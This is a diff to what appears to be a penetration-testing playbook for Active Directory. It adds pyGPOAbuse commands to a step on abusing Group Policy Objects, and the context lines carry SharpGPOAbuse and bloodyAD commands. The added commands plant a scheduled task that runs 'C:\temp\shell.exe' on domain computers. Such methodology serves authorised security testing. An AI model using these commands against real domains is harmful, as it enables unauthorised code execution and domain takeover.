@@ -1019,7 +1019,13 @@ SharpGPOAbuse.exe --AddComputerTask --TaskName "Updater" --Author <DOMAIN>\<USER
 bloodyAD --host <DOMAIN_CONTROLLER_IP> -d <DOMAIN> -u <USER> -p <PASSWORD> add genericAll '<GPO_NAME>' '<USER>'
 ```
 
-<b>Purpose:</b> use control of a Group Policy Object to run a command on a privileged computer.<br /><b>Prerequisites:</b> write access to a GPO linked to an OU containing the target; SharpGPOAbuse or BloodyAD.<br /><b>Look for:</b> a GPO you can edit and a computer that applies it.<br /><b>Decision:</b> the task is created → wait for policy refresh or trigger it. No GPO rights → continue with DCSync or credential reuse.<br /><b>Next step:</b> 80<br /><b>Next:</b> check for DCSync rights.<br /><b>Common mistake:</b> editing a GPO that is not linked to the target OU. Check the link before changing it.<br /><b>Evidence:</b> the GPO, the modification and the resulting execution.
+```bash
+# Linux alternative: write the same computer task from Kali, no Windows host needed
+pygpoabuse <DOMAIN>/<USERNAME>:<PASSWORD> -gpo '<GPO_NAME>' -command 'cmd.exe /c C:\temp\shell.exe'
+pygpoabuse <DOMAIN>/<USERNAME>:<PASSWORD> -gpo '<GPO_NAME>' -command 'cmd.exe /c C:\temp\shell.exe' -dc-ip <DOMAIN_CONTROLLER_IP>
+```
+
+<b>Purpose:</b> use control of a Group Policy Object to run a command on a privileged computer.<br /><b>Prerequisites:</b> write access to a GPO linked to an OU containing the target; SharpGPOAbuse, BloodyAD or pyGPOAbuse (Linux).<br /><b>Look for:</b> a GPO you can edit and a computer that applies it.<br /><b>Decision:</b> the task is created → wait for policy refresh or trigger it. No GPO rights → continue with DCSync or credential reuse.<br /><b>Next step:</b> 80<br /><b>Next:</b> check for DCSync rights.<br /><b>Common mistake:</b> editing a GPO that is not linked to the target OU. Check the link before changing it.<br /><b>Evidence:</b> the GPO, the modification and the resulting execution.
 
 ### Step 80 — DCSync
 
